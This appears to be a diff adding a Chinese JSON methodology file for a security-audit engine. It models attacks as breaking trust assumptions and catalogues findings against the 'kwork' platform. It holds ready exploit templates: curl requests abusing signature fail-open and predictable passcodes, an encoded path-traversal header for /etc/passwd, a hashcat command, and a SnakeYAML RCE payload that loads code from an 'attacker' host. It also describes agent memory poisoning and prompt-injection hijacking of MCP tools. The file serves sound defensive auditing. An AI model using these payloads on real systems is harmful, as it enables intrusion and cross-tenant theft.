@@ -1,0 +1,374 @@
+{
+  "model_id": "attack-method-model",
+  "version": "1.0",
+  "title": "攻击方法本质链模型 — 信任假设的识别与打破",
+  "core_principle": "攻击的本质不是'枚举 payload',而是'识别系统赖以成立的信任假设,然后构造打破该假设的输入并验证它真的被打破'。防守模型问'这一环能否被控制/伪造/绕过',攻击模型问'我怎么系统性地找到并打破这一环'——同一枚硬币的两面。最高级的攻击方法(无径之径)不依赖已知 payload 库,而是从'系统假设了什么'反推出'打破该假设的新路径'。",
+  "invariant": "任何攻击都是:找到一条让'系统的某个信任假设'不再成立的输入路径,并证明该假设确实被打破(接地)。payload 只是打破假设的具体载体,不是攻击的本质。",
+  "method": "essence-chain (见 README-essence-chain-method.md), 攻击视角",
+  "is_dual_of": "13 类防守机制本质模型 (每条防守链的每一环都是一个攻击假设面)",
+  "updated_at": "2026-06-02",
+
+  "essence_chain": {
+    "_doc": "攻击方法的生命周期链。逐环是'攻击者怎么做',与防守链逐环对偶。根/源头在 stage1(假设识别)——找错假设,后面全是无用功;找对假设,payload 只是工程。",
+    "links": [
+      {
+        "stage": 1,
+        "name": "信任假设识别 (Assumption Identification)",
+        "essence": "系统赖以安全成立的隐含假设是什么?(根/源头 — 这是攻击的真正起点,不是 payload)",
+        "question": "系统假设了什么是'可信的/不可能的/不会发生的'?这个假设写在哪(代码/配置/架构)?它真的成立吗?",
+        "anchor_types": [
+          {"type": "trust-anchor-assumption", "desc": "假设某个信任根可信(内网可信/上游header可信/IdP可信)", "attack_leverage": "最高价值 — 打破信任根=整条防线塌(对偶 auth 信任根)"},
+          {"type": "boundary-assumption", "desc": "假设某条边界不会被跨越(数据≠代码/租户隔离/沙箱)", "attack_leverage": "找边界上没被覆盖的那条路径(对偶 injection/isolation)"},
+          {"type": "impossibility-assumption", "desc": "假设某事'不可能发生'(用户不会改这个值/这个接口外部够不到/这个顺序不会乱)", "attack_leverage": "逻辑漏洞主战场 — 直接证伪'不可能'(对偶业务逻辑/状态机)"},
+          {"type": "completeness-assumption", "desc": "假设防护覆盖完整(所有入口都校验了/所有源都识别了)", "attack_leverage": "找被漏掉的那一个(对偶 source 漏识别/enforcement 漏覆盖)"},
+          {"type": "environment-assumption", "desc": "假设运行环境可信(配置不会被改/依赖不会被投毒/key不会泄露)", "attack_leverage": "供应链/配置/凭证泄露(对偶 encryption/supply)"}
+        ],
+        "failures_to_exploit": [
+          "假设写死在代码里且可观测(读源码即知系统信什么 — 白盒最大优势)",
+          "假设依赖外部条件(网络位置/上游/配置)而该条件可被攻击者影响",
+          "假设'内部数据/内部调用可信'(二阶注入/SSRF打内网的根源)",
+          "假设'正常用户不会这么做'(业务逻辑/竞态/顺序假设)"
+        ]
+      },
+      {
+        "stage": 2,
+        "name": "可达性建立 (Reachability)",
+        "essence": "攻击者可控的输入能否真的到达'假设成立的那个点'?",
+        "question": "从攻击者位置(外部/某权限/某租户)出发,有没有一条真实路径让我的输入触达打破假设所需的代码点/接口/状态?",
+        "failures_to_exploit": [
+          "外部可控源 → 危险点的完整数据流真实存在(对偶 injection 传播链)",
+          "接口/端口外部可直连(绕过网关那一跳 — 对偶 API-gateway 假设)",
+          "SSRF/重定向把'内部不可达'变'可达'",
+          "多步链:单步够不到,组合 auth-bypass + IDOR + path-traversal 才到(逻辑链)"
+        ]
+      },
+      {
+        "stage": 3,
+        "name": "打破构造 (Break Construction)",
+        "essence": "构造让假设不再成立的具体输入/操作序列。",
+        "question": "用什么输入/序列让这个假设破?是已知 payload 模式(传统),还是该假设特有的新构造(无径之径)?",
+        "construction_modes": [
+          {"mode": "known-pattern", "desc": "已知模式投影(系统已记录的 playbook/sink) — hunter 的活", "note": "高效但只能找已知类型的变体"},
+          {"mode": "assumption-driven", "desc": "从假设本身反推构造(无径之径) — researcher 的活", "note": "假设系统信X → 构造一个X为假但系统当真的输入,不查 payload 库"}
+        ],
+        "failures_to_exploit": [
+          "barrier 语境错误/可绕过(编码/大小写/二次解码)",
+          "签名/校验只覆盖部分字段(改未签名部分)",
+          "默认值/fail-open(缺参数时假设的'安全默认'其实放行)",
+          "类型/边界混淆(把A当B:aud不校验/受众混淆)"
+        ]
+      },
+      {
+        "stage": 4,
+        "name": "接地验证 (Grounding / Proof)",
+        "essence": "证明假设真的被打破了,而不是'看起来像'(防自欺+防误报)。",
+        "question": "我有没有可复现的证据证明假设确实破了?(代码佐证 + PoC 实证 + 区别于发现思路的二次验证)",
+        "failures_to_exploit": [
+          "可观测的状态改变(拿到不该有的数据/越权操作成功/执行了不该执行的)",
+          "PoC 可复现(def exploit(): 触发打印 [+] 漏洞存在)",
+          "白盒佐证:源码确认该路径真实存在且无 barrier"
+        ],
+        "anti_self_deception": [
+          "200 不等于成功(看 biz_code / 实际数据)",
+          "超管账号能做不等于越权(超管校准)",
+          "证伪方应换思路/persona,不与发现思路共用盲区(对偶 R3.7)"
+        ]
+      }
+    ]
+  },
+
+  "scenarios": {
+    "_doc": "攻击方法链 × 各防守机制 = 具体攻击面。每个实例 = 对某类防守机制,攻击者在 stage1 该盯哪个假设。这是攻击模型与 13 类防守模型的对偶映射表。",
+    "instances": [
+      {"id": "ATK-auth", "name": "打破认证信任", "target_mechanism": "auth", "key_assumption": "信任根可信(内网/上游header/IdP)", "primary_break": "伪造或绕过信任根:直连绕网关、伪造x-user-id、alg:none、HMAC不绑身份", "wujing_angle": "不打密码,打'系统凭什么信这个凭证'"},
+      {"id": "ATK-authz", "name": "打破授权边界", "target_mechanism": "authz", "key_assumption": "对象归属/租户/角色边界会被强制", "primary_break": "找缺 WHERE owner/tenant 的 findById(IDOR)、客户端可传提权标志、越权链", "wujing_angle": "假设每个对象访问都漏了归属校验,反向找哪个真漏了"},
+      {"id": "ATK-injection", "name": "打破数据/代码边界", "target_mechanism": "injection", "key_assumption": "所有污点源都识别了、边界完整", "primary_break": "找漏识别的源(二阶/间接/agent上下文)+ 边界缺失路径", "wujing_angle": "不试 payload 列表,先问'哪个源系统以为可信但其实可控'"},
+      {"id": "ATK-isolation", "name": "跨越隔离边界", "target_mechanism": "isolation", "key_assumption": "边界强制点覆盖所有路径", "primary_break": "找强制点漏覆盖/可绕的那条路径", "wujing_angle": "假设强制点有一条旁路,反向找它"},
+      {"id": "ATK-encryption", "name": "攻击密钥而非算法", "target_mechanism": "encryption", "key_assumption": "密钥安全(生成强/存储不泄露)", "primary_break": "找硬编码key/弱生成/日志泄露,不碰算法本身", "wujing_angle": "假设key在某处明文,反向找它(代码/配置/notebook/env/前端)"},
+      {"id": "ATK-data-exposure", "name": "找未覆盖的数据出口", "target_mechanism": "data_exposure", "key_assumption": "所有敏感出口都脱敏了", "primary_break": "追敏感值流到 response/log/error 而未脱敏的出口", "wujing_angle": "假设有一个出口忘了脱敏,反向从敏感源追所有出口"},
+      {"id": "ATK-ratelimit", "name": "绕过限流计数", "target_mechanism": "rate_limit", "key_assumption": "计数标识不可伪造、fail-close", "primary_break": "伪造计数key(换IP/换token/分布式)、触发fail-open", "wujing_angle": "假设限流的key可被攻击者控制,反向找它怎么算的"},
+      {"id": "ATK-audit", "name": "规避审计追溯", "target_mechanism": "audit", "key_assumption": "行为都被完整记录且不可篡改", "primary_break": "找漏记的动作/可篡改删除的日志/绕过记录点", "wujing_angle": "假设某条高危路径没留痕,反向找它"},
+      {"id": "ATK-content-filter", "name": "旁路内容过滤", "target_mechanism": "content_filter", "key_assumption": "危险内容必被拦截", "primary_break": "找fail-open/拦截覆盖漏的旁路/编码绕过", "wujing_angle": "假设过滤器有一条没覆盖的输入路径"},
+      {"id": "ATK-agent-memory", "name": "投毒Agent记忆", "target_mechanism": "agent_memory", "key_assumption": "写入记忆的内容可信", "primary_break": "通过低信任源(工具返回/抓取内容)写入恶意记忆污染后续决策(MINJA类)", "wujing_angle": "假设有一条不经验证的写入路径"},
+      {"id": "ATK-agent-sandbox", "name": "逃逸Agent沙箱", "target_mechanism": "agent_sandbox", "key_assumption": "受控执行不跨边界", "primary_break": "找能力授予默认过宽/边界强制不完整", "wujing_angle": "假设沙箱有一个默认开放的能力"},
+      {"id": "ATK-agent-action", "name": "劫持Agent意图", "target_mechanism": "agent_action", "key_assumption": "动作反映真实意图", "primary_break": "间接提示注入劫持意图→触发高危动作(无人类确认门)", "wujing_angle": "假设意图来源可被外部内容劫持"}
+    ],
+
+    "kwork_verified_instances": {
+      "_doc": "基于 kwork 平台实战验证的攻击场景实例。与 defense-baselines/kwork-auth-defense-model.json 中 DS-01~DS-10 对偶。每个场景映射到通用攻击方法链的具体环节。",
+      "instances": [
+        {
+          "id": "ATK-KWORK-01",
+          "name": "签名 Fail-Open 零认证利用",
+          "maps_to_generic": "ATK-auth",
+          "mirrors_defense": "DS-01",
+          "verified": true,
+          "severity": "CRITICAL",
+          "target_auth_type": "AUTH-01 KBC HMAC",
+          "assumption_broken": "系统假设'签名密钥配置一定存在'(environment-assumption) — 实际生产 yml 未配置 → null",
+          "attack_chain": {
+            "stage1_assumption": "KBCUtil.verifySignWithCredentials() 假设 appId/appToken 不为 null；开发者假设'异常时记日志并放行比拒绝更安全'",
+            "stage2_reachability": "SecurityConfig: /api/open/** → permitAll → 外部直达无需任何前置认证",
+            "stage3_break": "传入任意非空 sign/timestamp/nonce → null 检查触发 → return true → 进入业务层",
+            "stage4_grounding": "双环境验证(kworkdev + devtest): errorcode=0 '许可已成功更新' — 跨租户写操作成功"
+          },
+          "exploit_template": "curl -sk -X POST '{target}/kdmanage/api/open/v1/license/import?sign=anything&timestamp=1&nonce=x' -H 'Content-Type: application/json' -d '{\"tenantNum\":\"{victim_tenant}\",\"license\":\"payload\"}'",
+          "root_cause_code": "if (appId == null || appToken == null) { return true; // ← should be false }",
+          "detection_signal": "任意非空 sign 值均能通过签名校验进入业务层(对比: 空 sign 被拦截)"
+        },
+        {
+          "id": "ATK-KWORK-02",
+          "name": "HMAC 签名材料不完整 — 身份冒充",
+          "maps_to_generic": "ATK-auth",
+          "mirrors_defense": "DS-02",
+          "verified": false,
+          "severity": "HIGH",
+          "target_auth_type": "AUTH-04 ManageAuth HMAC",
+          "assumption_broken": "系统假设'持有密钥者身份是固定的' — 实际签名不绑定身份,持有密钥可冒充任意身份",
+          "attack_chain": {
+            "stage1_assumption": "ManageAuthFilter 假设只有合法 manage 服务持有 secretKey,因此签名通过=身份可信",
+            "stage2_reachability": "/openwork/manage/** 端点存活,ManageAuthFilter 拦截生效(401)",
+            "stage3_break": "HMAC = computeHmac(secretKey, timestamp) — 只签 timestamp; X-Manage-Tenant-Id / X-Manage-User-Id 读取在签名校验之后",
+            "stage4_grounding": "代码确凿 + 端点存活; 完整利用需 secretKey (内部威胁/密钥泄露场景)"
+          },
+          "exploit_precondition": "需持有 KWORK_MANAGE_SECRET_KEY",
+          "root_cause_code": "computeHmac(secretKey, timestampStr) // tenantId, userId 不在签名材料内",
+          "detection_signal": "修改 X-Manage-Tenant-Id header 后请求仍通过签名校验"
+        },
+        {
+          "id": "ATK-KWORK-03",
+          "name": "跨租户越权 — 请求参数不绑定 Token",
+          "maps_to_generic": "ATK-authz",
+          "mirrors_defense": "DS-03",
+          "verified": false,
+          "severity": "HIGH",
+          "target_auth_type": "AUTH-03 TenantUserToken JWT",
+          "assumption_broken": "系统假设'通过 @TokenVerify 的请求天然属于正确租户' — 实际 Controller 从 RequestParam 读 tenantId 不与 Token 比对",
+          "attack_chain": {
+            "stage1_assumption": "@TokenVerify(TENANT_USER) 只验证 token 签名和类别,不校验请求参数与 token 内租户是否一致",
+            "stage2_reachability": "持有任一租户的 TENANT_USER token + 目标端点接受 tenantId 作为 RequestParam",
+            "stage3_break": "用自己租户的 Token 认证 → 在 RequestParam 中指定目标租户 tenantId → 下游 @IgnoreAllInterceptors 绕过租户拦截器",
+            "stage4_grounding": "端点返回 500(非 403) — 进入业务层处理; 缺 TENANT_USER token 未完整利用"
+          },
+          "exploit_precondition": "需任一租户的 TENANT_USER 类 token",
+          "root_cause_code": "getERPToken(@RequestParam String tenantId) // 不与 TenantContext.getTenantCode() 比对",
+          "detection_signal": "请求 tenantId ≠ Token 内 tenantId 时未返回 403"
+        },
+        {
+          "id": "ATK-KWORK-04",
+          "name": "凭据明文存储 — 脱库冒充",
+          "maps_to_generic": "ATK-encryption",
+          "mirrors_defense": "DS-04",
+          "verified": true,
+          "severity": "HIGH",
+          "target_auth_type": "AUTH-06 MCP Token",
+          "assumption_broken": "系统假设'DB/Redis 不会被攻破'(environment-assumption) — 实际 appSecret 明文存 DB, mcpTokens 明文存 Redis",
+          "attack_chain": {
+            "stage1_assumption": "开发者信任 DB 物理安全 → appSecret 不加密; 信任 Redis 网络隔离 → mcpTokens 不加密",
+            "stage2_reachability": "SQL 注入/DB 备份泄露 → 读 t_cluster_connector.app_secret; Redis 未授权访问 → 读 session mcpTokens",
+            "stage3_break": "appSecret 可直接用于 POST mcpLogin.do 换取 cosmic_mcp_token; mcpTokens 可直接作为 Header 调用 MC 集群",
+            "stage4_grounding": "代码确认 app_secret 字段无 TypeHandler 加密; Redis session 写入代码无加密调用"
+          },
+          "exploit_template": "curl -X POST '{connectorUrl}/api/mcpLogin.do' -d '{\"appId\":\"{stolen_appId}\",\"appSecret\":\"{stolen_appSecret}\",\"clusterCode\":\"{cluster}\"}'",
+          "root_cause_code": "fields.put(\"mcpTokens\", nullSafe(session.getMcpTokens())); // 明文写 Redis",
+          "detection_signal": "DB 中 app_secret 列无 ENC: 前缀 = 明文存储"
+        },
+        {
+          "id": "ATK-KWORK-05",
+          "name": "永久 Token — 泄露即永久控制",
+          "maps_to_generic": "ATK-auth",
+          "mirrors_defense": "DS-05",
+          "verified": true,
+          "severity": "HIGH",
+          "target_auth_type": "AUTH-03 TenantUserToken JWT",
+          "assumption_broken": "系统假设'Token 泄露概率低可接受' — 实际 99年=永久凭据,无法吊销(JWT 无状态)",
+          "attack_chain": {
+            "stage1_assumption": "签发 99年 Token 的代码目的是'避免频繁刷新'(便利性假设压过安全)",
+            "stage2_reachability": "Token 在 Redis session / HTTP 传输 / 日志中可能泄露",
+            "stage3_break": "获取一次 Token → 99年内持续使用,无需再次认证; JWT 无状态无法服务端吊销",
+            "stage4_grounding": "代码确认: 99L * 365 * 24 * 3600 作为 accessTokenTtl"
+          },
+          "exploit_precondition": "获取一次 TenantUserToken(日志/中间人/Redis 读取)",
+          "root_cause_code": "long ninetyNineYearsInSeconds = 99L * 365 * 24 * 3600; // accessToken 99年",
+          "detection_signal": "JWT exp claim 值 = 签发时间 + 31亿秒"
+        },
+        {
+          "id": "ATK-KWORK-06",
+          "name": "弱密码哈希 — 离线爆破",
+          "maps_to_generic": "ATK-encryption",
+          "mirrors_defense": "DS-06",
+          "verified": true,
+          "severity": "MEDIUM",
+          "target_auth_type": "AUTH-12 UUID Token (Horosa)",
+          "assumption_broken": "系统假设'攻击者拿不到密码哈希' — MD5+固定salt 无迭代,GPU 可 10^10/sec 爆破",
+          "attack_chain": {
+            "stage1_assumption": "开发时 MD5 被认为'足够安全'(时代局限); salt 硬编码为 'as'",
+            "stage2_reachability": "SQL 注入 / DB 备份泄露 → 获取密码哈希",
+            "stage3_break": "MD5(password + 'as') 无迭代 → hashcat -m 10 (MD5+salt) GPU 破解",
+            "stage4_grounding": "代码确认: MD5Utility.encryptWithSalt(pwd, 'as')"
+          },
+          "exploit_template": "hashcat -m 10 -a 0 hashes.txt wordlist.txt --hex-salt=6173",
+          "root_cause_code": "public static final String PWD_SALT = PropertyPlaceholder.getProperty(\"privilege.pwdsalt\", \"as\");",
+          "detection_signal": "密码哈希为 32位hex(MD5 输出) + 固定 salt = 'as'"
+        },
+        {
+          "id": "ATK-KWORK-07",
+          "name": "路径穿越 — 编码绕过净化",
+          "maps_to_generic": "ATK-injection",
+          "mirrors_defense": "DS-07",
+          "verified": false,
+          "severity": "HIGH",
+          "target_auth_type": "fileserver",
+          "assumption_broken": "系统假设'校验过就安全了'(completeness-assumption) — 校验在解码前,解码后路径穿越未被检测",
+          "attack_chain": {
+            "stage1_assumption": "checkUrl() 假设输入已是最终形态 — 实际 URLDecoder.decode() 在其之后",
+            "stage2_reachability": "fileserver /file/preview 端点通过 preview.url header 接收路径(需内网直连)",
+            "stage3_break": "preview.url: %2e%2e%2f%2e%2e%2fetc%2fpasswd → checkUrl 不含'../' → 通过 → decode → ../../etc/passwd",
+            "stage4_grounding": "代码确凿; UAT 网关不可达(fileserver 独立部署)"
+          },
+          "exploit_template": "curl -H 'preview.url: %2e%2e%2f%2e%2e%2fetc%2fpasswd' '{fileserver}/file/preview'",
+          "root_cause_code": "checkUrl(previewUrl); previewUrl = URLDecoder.decode(previewUrl, \"UTF-8\"); File file = new File(cacheDir + previewUrl);",
+          "detection_signal": "checkUrl() 调用在 URLDecoder.decode() 之前(代码顺序)"
+        },
+        {
+          "id": "ATK-KWORK-08",
+          "name": "MCP 委托代理 — Confused Deputy",
+          "maps_to_generic": "ATK-agent-action",
+          "mirrors_defense": "DS-08",
+          "verified": false,
+          "severity": "HIGH",
+          "target_auth_type": "AUTH-06 MCP Token + AUTH-03 TenantUserToken",
+          "assumption_broken": "系统假设'Agent 的工具调用意图来自用户' — 实际可被间接 Prompt Injection 劫持",
+          "attack_chain": {
+            "stage1_assumption": "Harness 执行 MCP 工具调用时,不区分意图来源(用户消息 vs 被注入内容)",
+            "stage2_reachability": "攻击者可在 Agent 读取的内容中植入指令(网页/文档/工具返回/RAG 上下文)",
+            "stage3_break": "Agent 读取恶意内容 → '以为'是用户要求 → 调用 MCP 工具 → 使用用户凭据执行攻击者意图",
+            "stage4_grounding": "理论场景,需 Agent 无高危操作确认门 + 可影响 Agent 输入"
+          },
+          "exploit_precondition": "能影响 Agent 输入源(间接注入)",
+          "root_cause_code": "// Harness 中 MCP 工具调用无独立于 Agent 的用户确认门",
+          "detection_signal": "高危 MCP 操作(写/删)无需用户二次确认即可执行"
+        },
+        {
+          "id": "ATK-KWORK-09",
+          "name": "Super Token/App 特权绕过",
+          "maps_to_generic": "ATK-auth",
+          "mirrors_defense": "DS-09",
+          "verified": true,
+          "severity": "MEDIUM",
+          "target_auth_type": "AUTH-12 UUID Token + AUTH-13 TransCode ACL",
+          "assumption_broken": "系统假设'硬编码的特权入口只有合法内部人知道' — 配置文件在代码仓库中可读",
+          "attack_chain": {
+            "stage1_assumption": "superToken/superApp 是'开发调试用的快捷方式',假设攻击者不知道其值",
+            "stage2_reachability": "tokentrans.json / transcodeappauth.json 在代码仓库中 → 克隆仓库即可读取",
+            "stage3_break": "使用 superToken 作为 Token header → UserTokenInterceptor 直接设置管理员身份; 或使用 superApp 作为 ClientApp → 绕过全部 ACL",
+            "stage4_grounding": "配置文件代码确认: superApp=[1,2,3,4,5,6,100,horosa,spacex_home]"
+          },
+          "exploit_template": "发送请求 Header: Token={superToken_value}, ClientApp=horosa",
+          "root_cause_code": "if(superToken.containsKey(token)) { TransData.setCurrentUser(obj); return true; }",
+          "detection_signal": "配置文件中存在硬编码的特权 token/app 列表"
+        },
+        {
+          "id": "ATK-KWORK-10",
+          "name": "日期口令 — 可预测的访问控制",
+          "maps_to_generic": "ATK-auth",
+          "mirrors_defense": "DS-10",
+          "verified": true,
+          "severity": "MEDIUM",
+          "target_auth_type": "AUTH-06 MCP Token",
+          "assumption_broken": "系统假设'只有管理员知道口令' — 口令是当天日期(任何人都知道)",
+          "attack_chain": {
+            "stage1_assumption": "全局 MCP 配置用日期口令保护,开发者假设'简单但足够'",
+            "stage2_reachability": "McpConfigController 接受 X-Global-Mcp-Passcode header",
+            "stage3_break": "构造 header: X-Global-Mcp-Passcode: {yyyyMMdd 当天日期} → hasValidGlobalMcpPasscode() 对比通过",
+            "stage4_grounding": "代码确认: LocalDate.now().format(BASIC_ISO_DATE) 作为期望值"
+          },
+          "exploit_template": "curl -H 'X-Global-Mcp-Passcode: 20260602' '{target}/mcp/config/global'",
+          "root_cause_code": "String expected = LocalDate.now(GLOBAL_MCP_PASSCODE_ZONE).format(DateTimeFormatter.BASIC_ISO_DATE);",
+          "detection_signal": "访问控制依赖可预测的值(当天日期)"
+        },
+        {
+          "id": "ATK-KWORK-11",
+          "name": "SnakeYAML 反序列化 RCE — 用户上传 YAML",
+          "maps_to_generic": "ATK-injection",
+          "mirrors_defense": null,
+          "verified": "code-confirmed",
+          "severity": "HIGH",
+          "target_auth_type": "AUTH-03 kdmanage JWT",
+          "assumption_broken": "系统假设'YAML 内容是安全的配置结构' — 实际 SnakeYAML 默认允许 !! 标签实例化任意 Java 类(boundary-assumption: 数据/代码边界被 YAML 类型标签打破)",
+          "attack_chain": {
+            "stage1_assumption": "AgentAppService/SkillAppService 假设用户上传的 agent.yaml/skill.yaml 仅包含普通配置数据",
+            "stage2_reachability": "认证后用户通过 kdmanage API 上传 Base64 编码的 YAML 文件 → decodeAgentBase64Text() → parseAgentYamlToMap()",
+            "stage3_break": "YAML 内容包含 !!javax.script.ScriptEngineManager → SnakeYAML Yaml.load() 实例化任意类触发 URLClassLoader RCE",
+            "stage4_grounding": "代码确认: new Yaml().load(yamlContent) 无 SafeConstructor, yamlContent 来源为用户 Base64 上传"
+          },
+          "exploit_template": "上传 agent.yaml Base64: !!javax.script.ScriptEngineManager [!!java.net.URLClassLoader [[!!java.net.URL [\"http://attacker/\"]]]]",
+          "root_cause_code": "Object loaded = new Yaml().load(yamlContent); // 未使用 SafeConstructor",
+          "detection_signal": "grep 'new Yaml()' 无 SafeConstructor 参数 + 输入来源为用户上传"
+        }
+      ]
+    }
+  },
+
+  "engine_self_dos_instances": {
+    "_doc": "引擎自身(secposture-engine)硬闸族的自 DoS 复发模式实例。区别于外部攻击场景: 这里'攻击者'是编排流程本身, 打破的假设是开发者'加一道前置只会更严, 不会更松'。映射 ATK 通用链的 impossibility/completeness 假设破。增量变体狩猎(hunt-on-commit)命中。",
+    "recurring_pattern": "gate-precondition-lifecycle-decoupling — 硬闸前置的声明/兑现生命周期与受保护对象真实通道解耦, 在 deny/降级分支留孤儿副作用 → 闸反向永久拒绝。",
+    "instances": [
+      {
+        "id": "ATK-ENGINE-01",
+        "name": "写入硬闸鸡生蛋 (sync_plan 第四前置)",
+        "maps_to_generic": "completeness-assumption",
+        "finding": "find-d30bc8983eec",
+        "verified": true,
+        "status": "fixed",
+        "assumption_broken": "开发者假设'调用方能在 record_finding 之前为该 finding 声明 sync_plan' — 实际 finding_id 在函数内部生成, 调用方无法预知 → 升 main 第四前置 sync_plan 恒不可满足 → main 通道恒拒(self-DoS)",
+        "stage4_grounding": "代码确认 + 修复(新增 affected_knowledge 随发现声明)"
+      },
+      {
+        "id": "ATK-ENGINE-02",
+        "name": "完成硬闸孤儿 sync_plan (写入修复的镜像)",
+        "maps_to_generic": "impossibility-assumption",
+        "finding": "find-8802c692ecc2",
+        "verified": true,
+        "status": "candidate/latent",
+        "assumption_broken": "开发者假设'声明了 sync_plan 的发现都会升 main 并最终 commit' — 实际 plan_sync 在闸2前无条件调用, 而默认大脑流的新发现常被降级 candidate, 留下 committed=0 孤儿; 生产无 commit_sync 调用方、无 cleanup → 闸3 sync_uncommitted 永久拒绝标 processed(completion self-DoS)",
+        "attack_chain": {
+          "stage1_assumption": "record_finding(main+enforce) 里 plan_sync 早于且独立于 check_main_channel 决策",
+          "stage2_reachability": "默认大脑流: 新发现缺 skeptic verdict/未进 validation 相位 → 闸2 降级 candidate(常态路径)",
+          "stage3_break": "降级分支不回滚刚写的 sync_plans 行 → committed=0 孤儿",
+          "stage4_grounding": "隔离 HOME PoC 复现完成死锁(打印 [+] 漏洞存在) + 全仓 grep 确认 commit_sync 零生产调用/无 cleanup"
+        },
+        "exploit_precondition": "默认大脑流随发现传 affected_knowledge (本 commit 既定目标; 当前 latent 未接线)",
+        "root_cause_code": "if affected_knowledge: plan_sync(...)  # 在 check_main_channel 之前; except MainChannelDenied: eff_channel='candidate'  # 不回滚 sync_plans",
+        "detection_signal": "check_sync_committed(run_id) 对一个无 main 发现的 run 返回 (False, [finding_id]); 狩猎请求反复标 incomplete",
+        "fix_options": ["plan_sync 移到闸2放行成功之后", "降级分支删除该 sync_plans 行", "check_sync_committed 按真实通道过滤孤儿"]
+      }
+    ],
+    "detection_heuristic": "审引擎硬闸/前置校验变更时必查: (1)前置声明是否早于且独立于闸决策? (2)deny/降级分支是否回滚已产生副作用(DB行/状态)? (3)前置兑现是否有生产调用方(非仅测试)? 三者任一'是/否/否'即高度怀疑 self-DoS。"
+  },
+
+  "wujing_protocol": {
+    "_doc": "无径之径攻击协议 — researcher 角色专用。攻击方法的最高层:不依赖系统已记录的方法,从信任假设反推新路径。",
+    "principle": "假设目标必有漏洞(不是'有没有',是'在哪'),且刻意不走系统已记录的传统方法(playbook/sink/detect-strategy 覆盖的路径)。",
+    "steps": [
+      "1. 列假设:读源码/架构,列出系统'赖以安全成立'的所有信任假设(stage1 anchor_types 逐类问)。",
+      "2. 排除传统:对每个假设,查它的常规打破方式是否已在系统传统方法库里(researcher.is_traditional_path)——已覆盖的交给 hunter,自己跳过。",
+      "3. 换角度:对剩下的假设,用 stage1 的非常规视角问:换抽象层次?换信任主体?组合多步?质疑'本该安全'的设计前提?",
+      "4. 反推构造:assumption-driven 构造(stage3 known-pattern 之外),从'假设为假'反推输入,不查 payload 库。",
+      "5. 接地或弃:走假设-验证闭环(≤3轮防循环走错路),接地写 hypothesis_finding;未接地留候选池。",
+      "6. 沉淀:接地的新路径经≥2验证晋升弹药库——于是它变成新的'传统方法',下轮自己要避开它(复利)。"
+    ]
+  },
+
+  "audit_method": {
+    "_doc": "用攻击方法模型驱动一次主动狩猎",
+    "steps": [
+      "1. 枚举假设:对目标,用 stage1 五类 anchor 逐类列出系统的信任假设(白盒读源码最有优势)。",
+      "2. 分流:每个假设的常规打破方式 → hunter(固定模式);非常规/未覆盖 → researcher(无径之径)。",
+      "3. 建可达:对每个要打的假设,先确认 stage2 可达性(输入真能到那个点)。",
+      "4. 构造打破:hunter 用 known-pattern,researcher 用 assumption-driven。",
+      "5. 接地验证:stage4 双重确认(代码佐证+PoC),换思路证伪防误报。",
+      "6. 记录现状+沉淀:打破成功的假设写 finding/hypothesis_finding,新路径回流弹药库。"
+    ]
+  }
+}
